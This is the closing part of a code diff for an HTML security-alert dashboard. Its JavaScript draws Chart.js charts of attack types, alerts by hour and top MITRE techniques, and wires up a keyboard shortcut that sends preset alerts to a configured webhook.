+        options: { indexAxis: 'y', responsive: true, maintainAspectRatio: false, plugins: { legend: { display: false }, title: { display: true, text: 'Attack Types', color: '#e6edf3', font: { size: 14 } } }, scales: { x: { ticks: { color: '#8b949e' }, grid: { color: '#30363d' } }, y: { ticks: { color: '#8b949e' }, grid: { display: false } } } }
+      });
+
+      // Timeline Chart
+      const tlCtx = document.getElementById('timelineChart').getContext('2d');
+      if (timelineChart) timelineChart.destroy();
+      const hours = Array.from({length: 24}, (_, i) => i);
+      timelineChart = new Chart(tlCtx, {
+        type: 'line',
+        data: { labels: hours.map(h => `${h}:00`), datasets: [{ label: 'Alerts', data: hours.map(h => timelineData[h] || 0), borderColor: '#58a6ff', backgroundColor: 'rgba(88,166,255,0.1)', fill: true, tension: 0.3, pointRadius: 3 }] },
+        options: { responsive: true, maintainAspectRatio: false, plugins: { legend: { display: false }, title: { display: true, text: 'Alerts by Hour (24h)', color: '#e6edf3', font: { size: 14 } } }, scales: { x: { ticks: { color: '#8b949e' }, grid: { color: '#30363d' } }, y: { ticks: { color: '#8b949e' }, grid: { color: '#30363d' } } } }
+      });
+
+      // MITRE Chart
+      const mitreCtx = document.getElementById('mitreChart').getContext('2d');
+      if (mitreChart) mitreChart.destroy();
+      const topMitre = Object.entries(mitreCounts).sort((a,b) => b[1]-a[1]).slice(0, 10);
+      mitreChart = new Chart(mitreCtx, {
+        type: 'bar',
+        data: { labels: topMitre.map(([t]) => t), datasets: [{ label: 'Count', data: topMitre.map(([,c]) => c), backgroundColor: '#a371f7', borderRadius: 4 }] },
+        options: { indexAxis: 'y', responsive: true, maintainAspectRatio: false, plugins: { legend: { display: false }, title: { display: true, text: 'Top 10 MITRE Techniques', color: '#e6edf3', font: { size: 14 } } }, scales: { x: { ticks: { color: '#8b949e' }, grid: { color: '#30363d' } }, y: { ticks: { color: '#8b949e' }, grid: { display: false } } } }
+      });
+    }
+
+    // Init
+    loadReports();
+    refreshStats();
+    document.getElementById('webhookDisplay').textContent = document.getElementById('webhookUrl').value;
+
+    document.addEventListener('keydown', (e) => {
+      if (e.key === 'Enter' && (e.ctrlKey || e.metaKey)) {
+        const preset = presets[document.getElementById('preset')?.value];
+        if (preset) sendAlert(preset);
+      }
+    });
+  </script>
+  <style>
+    @keyframes slideIn {from{opacity:0;transform:translateY(-10px)}to{opacity:1;transform:translateY(0)}}
+  </style>
+</body>
+</html>
